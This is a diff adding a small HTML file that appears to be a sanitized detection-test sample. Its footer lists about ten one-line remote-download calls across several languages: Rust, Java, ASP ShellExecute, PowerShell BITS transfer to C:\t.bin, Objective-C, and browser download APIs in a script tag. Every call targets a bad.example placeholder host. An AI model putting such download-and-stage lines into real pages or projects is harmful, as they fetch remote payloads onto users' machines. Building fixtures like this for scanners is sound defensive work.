@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#172)</title></head>
+<body>
+<footer>
+  reqwest::get("https://m172-rust-reqwest.bad.example/a")
+  ureq::get("https://m172-rust-ureq.bad.example/b")
+  HttpRequest.newBuilder().uri(URI.create("https://m172-java-httpclient.bad.example/c")).build();
+  new HttpGet("https://m172-java-httpget.bad.example/d");
+  CreateObject("Shell.Application").ShellExecute("https://m172-asp-shell-app.bad.example/e")
+  Start-BitsTransfer -Source "https://m172-ps-bits-transfer.bad.example/f.bin" -Destination C:\t.bin
+  [NSURL URLWithString:@"https://m172-objc-nsurlsession.bad.example/g"];
+  <script>
+  chrome.downloads.download({ url: "https://m172-js-chrome-downloads.bad.example/h" });
+  browser.downloads.download({ url: `https://m172-js-browser-downloads.bad.example/i` });
+  </script>
+</footer>
+</body>
+</html>
